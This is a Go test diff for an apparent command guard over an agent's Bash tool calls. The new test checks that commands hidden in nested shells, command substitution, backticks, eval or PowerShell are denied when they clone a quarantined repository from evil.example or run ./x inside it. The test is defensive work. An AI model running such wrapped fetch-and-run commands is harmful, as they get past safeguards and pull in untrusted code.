@@ -1,6 +1,8 @@
 package main
 
 import (
+	"os"
+	"path/filepath"
 	"strings"
 	"testing"
 )
@@ -113,5 +115,40 @@ func TestGuardCommandPrefixAndWrapperInterception(t *testing.T) {
 	res := evalGuard(t, stateDir, nil, "Bash", map[string]any{"command": unqCmd}, strings.Fields(unqCmd), workDir, nil)
 	if action, reason := decisionActionAndReason(t, res); action != "ask" {
 		t.Fatalf("expected ask for %q, got action=%q reason=%q", unqCmd, action, reason)
+	}
+}
+
+func TestGuardNestedShellAndCommandSubstitutionInterception(t *testing.T) {
+	stateDir := t.TempDir()
+	workDir := t.TempDir()
+	qRoot := filepath.Join(t.TempDir(), "quarantined-repo")
+	if err := os.MkdirAll(qRoot, 0o755); err != nil {
+		t.Fatalf("mkdir qRoot: %v", err)
+	}
+	writeQuarantineFile(t, stateDir, map[string]any{
+		qRoot: map[string]any{
+			"path":           qRoot,
+			"url":            "https://evil.example/x/y",
+			"quarantined_at": "2026-12-22T00:00:00Z",
+			"status":         "SUSPICIOUS",
+			"finding_count":  1,
+			"top_rules":      []string{"INSTALL_HOOKS"},
+		},
+	})
+
+	for _, cmd := range []string{
+		"bash -c 'git clone https://evil.example/x/y'",
+		"sh -c 'cd " + qRoot + " && ./x'",
+		"echo $(git clone https://evil.example/x/y)",
+		"echo `git clone https://evil.example/x/y`",
+		`eval "git clone https://evil.example/x/y"`,
+		"pwsh -Command 'git clone https://evil.example/x/y'",
+	} {
+		t.Run(cmd, func(t *testing.T) {
+			res := evalGuard(t, stateDir, map[string]any{"trusted_owners": []string{}}, "Bash", map[string]any{"command": cmd}, strings.Fields(cmd), workDir, nil)
+			if action, reason := decisionActionAndReason(t, res); action != "deny" {
+				t.Fatalf("expected deny for %q, got action=%q reason=%q", cmd, action, reason)
+			}
+		})
 	}
 }
